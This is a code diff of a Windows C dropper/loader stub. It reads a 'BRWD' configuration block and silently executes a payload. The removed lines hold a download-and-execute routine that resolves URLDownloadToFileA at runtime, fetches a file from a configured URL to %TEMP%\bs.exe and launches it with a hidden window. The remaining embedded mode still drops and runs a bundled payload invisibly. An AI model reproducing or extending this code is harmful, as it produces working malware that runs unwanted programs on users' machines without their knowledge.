@@ -3,7 +3,6 @@
 
 #define CONFIG_MAGIC    "BRWD"
 #define CONFIG_MAGIC_LEN 4
-#define MODE_DOWNLOAD   0x01
 #define MODE_EMBEDDED   0x02
 
 static char gModulePath[MAX_PATH];
@@ -47,50 +46,19 @@ static DWORD WINAPI RunnerThread(LPVOID param) {
     (void)param;
     int cfgOff;
     unsigned char mode;
-    unsigned short urlLen;
     unsigned int embLen;
-    char url[640];
     char tmpPath[MAX_PATH];
     char cmdLine[1200];
     HANDLE hFile;
     DWORD written;
     STARTUPINFOA si;
     PROCESS_INFORMATION pi;
-    HRESULT (WINAPI *pDownload)(LPUNKNOWN,LPCSTR,LPCSTR,DWORD,LPBINDSTATUSCALLBACK);
-
     cfgOff = FindConfig();
     if (cfgOff < 0) return 1;
 
     mode = (unsigned char)gConfigBuf[cfgOff + CONFIG_MAGIC_LEN];
 
-    if (mode == MODE_DOWNLOAD) {
-        urlLen = *(unsigned short *)(gConfigBuf + cfgOff + CONFIG_MAGIC_LEN + 1);
-        if (urlLen > sizeof(url) - 1) return 1;
-        memcpy(url, gConfigBuf + cfgOff + CONFIG_MAGIC_LEN + 3, urlLen);
-        url[urlLen] = '\0';
-
-        HMODULE hUrlmon = LoadLibraryA("urlmon.dll");
-        if (!hUrlmon) return 1;
-
-        pDownload = (void *)GetProcAddress(hUrlmon, "URLDownloadToFileA");
-        if (!pDownload) return 1;
-
-        GetTempPathA(MAX_PATH, tmpPath);
-        strcat(tmpPath, "bs.exe");
-
-        if (pDownload(NULL, url, tmpPath, 0, NULL) != S_OK) return 1;
-
-        snprintf(cmdLine, sizeof(cmdLine), "\"%s\"", tmpPath);
-        ZeroMemory(&si, sizeof(si));
-        si.cb = sizeof(si);
-        si.dwFlags = STARTF_USESHOWWINDOW;
-        si.wShowWindow = SW_HIDE;
-        CreateProcessA(NULL, cmdLine, NULL, NULL, FALSE,
-                        CREATE_NO_WINDOW, NULL, NULL, &si, &pi);
-        CloseHandle(pi.hProcess);
-        CloseHandle(pi.hThread);
-
-    } else if (mode == MODE_EMBEDDED) {
+    if (mode == MODE_EMBEDDED) {
         embLen = *(unsigned int *)(gConfigBuf + cfgOff + CONFIG_MAGIC_LEN + 1);
         if (embLen > 2*1024*1024) return 1;
 
@@ -112,6 +80,8 @@ static DWORD WINAPI RunnerThread(LPVOID param) {
                         CREATE_NO_WINDOW, NULL, NULL, &si, &pi);
         CloseHandle(pi.hProcess);
         CloseHandle(pi.hThread);
+    } else {
+        return 1;
     }
 
     return 0;
